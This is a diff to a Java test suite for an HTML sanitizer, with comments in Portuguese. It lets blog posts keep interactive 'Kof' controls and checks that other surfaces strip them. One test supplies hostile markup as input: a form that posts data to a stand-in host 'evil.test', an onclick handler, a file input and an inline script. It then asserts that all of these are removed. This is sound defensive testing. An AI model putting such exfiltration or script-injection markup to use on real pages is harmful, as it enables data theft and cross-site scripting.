@@ -664,18 +664,61 @@ class SafeHtmlTests {
 
 	@Test
 	void controlElementsStayOutOfEveryOtherSurface() {
-		// A permissao dos controles e da PAGINA do Kof interativo. A bio do perfil e o projeto nao
-		// ganham formularios so porque o quadro ganhou.
+		// A permissao dos controles e da PAGINA e do POST DE BLOG do Kof interativo. A bio do perfil,
+		// o projeto e o portfolio nao ganham formularios so porque o quadro ganhou.
 		String html = "<p>antes</p><form data-kof-id=\"f\"><input type=\"text\"><button>ok</button></form>"
 			+ "<p>depois</p>";
 
 		for (String fora : new String[] { SafeHtml.sanitizeProfileHtml(html), SafeHtml.sanitizeProjectHtml(html),
-				SafeHtml.sanitizeBlogHtml(html) }) {
+				SafeHtml.sanitizePortfolioHtml(html) }) {
 			assertThat(fora).contains("antes").contains("depois").doesNotContain("<form").doesNotContain("<input")
 				.doesNotContain("<button");
 		}
-		// A pagina do post e a que tem quadro: la os controles ficam, com os `data-*` do script.
+		// A pagina do post e o post de blog sao os que tem quadro: la os controles ficam, com os
+		// `data-*` do script.
 		assertThat(SafeHtml.sanitizePageHtml(html)).contains("<form data-kof-id=\"f\">").contains("<input");
+		assertThat(SafeHtml.sanitizeBlogHtml(html)).contains("<form data-kof-id=\"f\">").contains("<input");
+	}
+
+	@Test
+	void blogKofInteractiveControlsSurviveTheSanitizer() {
+		// O post de blog e uma pagina inteira do autor, exibida no mesmo quadro isolado da Página:
+		// os controles e os `data-*` do Kof chegam ao post publicado.
+		String post = """
+			<button type="button" data-kof-id="mais">+1</button>
+			<span data-kof-id="total">0</span>
+			<script type="text/kof">
+			main() {
+			  var total = 0
+			  ui.onClick("mais", () -> {
+			    total = total + 1
+			    ui.setText("total", total)
+			  })
+			}
+			</script>
+			""";
+
+		String clean = SafeHtml.requireBlogHtml(post);
+
+		assertThat(clean).contains("<button").contains("data-kof-id=\"mais\"").contains("type=\"button\"")
+			.contains("+1</button>").contains("<span data-kof-id=\"total\">0</span>")
+			.contains("<script type=\"text/kof\">");
+	}
+
+	@Test
+	void blogKofControlsKeepTheSameProtectionsAsThePage() {
+		// O que continua barrado no blog: envio para fora, eventos, tipo de arquivo e script comum.
+		String clean = SafeHtml.sanitizeBlogHtml("""
+			<form action="https://evil.test/coletar" method="post" enctype="text/plain" target="_top"
+			  data-kof-id="f"><input data-kof-id="arquivo" type="file">
+			  <button type="submit" formaction="https://evil.test/y" onclick="alert(1)">ok</button></form>
+			<script>alert(2)</script>
+			""");
+
+		assertThat(clean).contains("<form data-kof-id=\"f\">").contains("<button type=\"submit\">");
+		assertThat(clean).doesNotContain("evil.test").doesNotContain("action=").doesNotContain("method=")
+			.doesNotContain("enctype=").doesNotContain("target=").doesNotContain("formaction")
+			.doesNotContain(" on").doesNotContain("file").doesNotContain("alert").doesNotContain("<script");
 	}
 
 	@Test
